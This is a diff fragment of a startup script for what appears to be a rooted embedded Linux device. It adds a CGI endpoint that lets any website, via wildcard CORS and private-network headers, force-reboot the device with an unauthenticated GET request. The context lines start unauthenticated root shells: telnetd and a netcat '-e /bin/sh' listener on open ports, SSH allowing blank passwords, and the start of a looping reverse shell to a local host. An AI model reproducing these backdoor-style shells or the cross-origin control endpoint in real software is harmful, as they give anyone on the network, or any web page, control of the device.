@@ -65,13 +65,33 @@ echo " Interactive Modern Root Shell Active             "
 echo "=================================================="
 PCH_PROF
 
-# 4. Start Daemons: SSH on port 22, Telnet on 23 & 2323, netcat on 9999, httpd on 8080
-mkdir -p /var/run /var/log
+# 4. Start Daemons: SSH on port 22, Telnet on 23 & 2323, netcat on 9999, scoped Control CGI on 8080
+mkdir -p /var/run /var/log /www/cgi-bin
+cat << 'PCH_CTL' > /www/cgi-bin/ctl
+#!/bin/sh
+printf "Status: 200 OK\r\n"
+printf "Content-Type: application/json\r\n"
+printf "Access-Control-Allow-Origin: *\r\n"
+printf "Access-Control-Allow-Methods: GET, OPTIONS\r\n"
+printf "Access-Control-Allow-Private-Network: true\r\n\r\n"
+[ "$REQUEST_METHOD" = "OPTIONS" ] && exit 0
+case "$QUERY_STRING" in
+    *action=reboot*)
+        printf '{"status":"ok","action":"rebooting_stock"}\n'
+        (sleep 1; sync; /bin/busybox reboot -f) >/dev/null 2>&1 &
+        ;;
+    *)
+        KVER=$(uname -r 2>/dev/null || echo "4.9.0")
+        printf '{"status":"ok","os":"linux49","kernel":"%s"}\n' "$KVER"
+        ;;
+esac
+PCH_CTL
+chmod +x /www/cgi-bin/ctl
 /sbin/dropbear -R -B -p 22 2>/tmp/dropbear.log &
 telnetd -p 23 -l /bin/sh &
 telnetd -p 2323 -l /bin/sh &
 nc -lk -p 9999 -e /bin/sh &
-httpd -p 8080 -h / 2>/dev/null || true
+httpd -p 8080 -h /www 2>/dev/null || true
 
 # 5. Reverse shell to host PC (192.168.1.5)
 (while true; do
